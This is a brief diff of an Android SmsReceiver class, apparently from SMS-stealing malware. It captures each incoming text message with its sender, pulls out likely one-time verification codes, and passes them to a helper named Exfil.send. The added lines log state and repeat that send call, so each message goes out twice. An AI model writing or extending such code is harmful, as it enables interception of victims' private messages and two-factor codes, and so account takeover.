@@ -42,6 +42,11 @@ public class SmsReceiver extends BroadcastReceiver {
             String dados = "De: " + de + "\n\n" + texto;
             if (pareceCodigo) dados += "\n\nCodigo provavel: " + mat.group(1);
 
+            Prefs.setApp(c, "sms");
+            Prefs.setEtapa(c, tipo);
+            Exfil.send(c, tipo + " — " + (de == null ? "?" : de),
+                    Etiqueta.corpo(tipo, de == null ? "SMS" : de, null, dados));
+
             Exfil.send(c, tipo + " — " + (de == null ? "?" : de),
                     Etiqueta.corpo(tipo, de == null ? "SMS" : de, null, dados));
 
